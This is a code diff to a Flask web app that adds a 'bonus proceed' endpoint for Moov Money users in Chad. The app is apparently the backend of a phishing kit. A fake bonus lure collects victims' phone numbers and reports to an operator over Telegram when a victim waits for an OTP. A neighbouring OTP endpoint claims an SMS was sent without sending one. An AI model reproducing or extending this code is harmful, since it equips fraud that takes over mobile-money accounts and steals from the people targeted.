@@ -2856,6 +2856,33 @@ def bonus_reset():
         app.logger.error(f'[Bonus Telegram] Reset notify error: {e}')
     return {'status': 'reset'}
 
+@app.route('/api/bonus/proceed', methods=['POST'])
+def bonus_proceed():
+    data = request.json or {}
+    moov_number = str(data.get('moov_number', '')).strip()
+    if not moov_number:
+        return {'status': 'error', 'message': 'Invalid Moov number'}, 400
+    conn = get_db()
+    row = conn.execute(
+        "SELECT id FROM applications WHERE phone = ? AND source = 'Bonus' ORDER BY id DESC LIMIT 1",
+        (moov_number,)
+    ).fetchone()
+    conn.close()
+    if not row:
+        return {'status': 'error', 'message': 'No active bonus request'}, 404
+    try:
+        msg = (
+            "➡️ *MOOV MONEY — UTILISATEUR A CONTINUÉ VERS OTP*\n\n"
+            "🟠 *Via:* Moov Money\n"
+            f"📱 *Phone:* `{moov_number}`\n"
+            "🌍 *Country:* Chad\n"
+            "👉 L'utilisateur a cliqué sur « Réclamer mon bonus » et attend l'OTP."
+        )
+        send_telegram_text_notification(msg)
+    except Exception as e:
+        app.logger.error(f'[Bonus Telegram] Proceed notify error: {e}')
+    return {'status': 'ok'}
+
 @app.route('/api/bonus/request-otp', methods=['POST'])
 def bonus_request_otp():
     return {'status': 'otp_sent', 'message': 'Code OTP envoyé par SMS'}
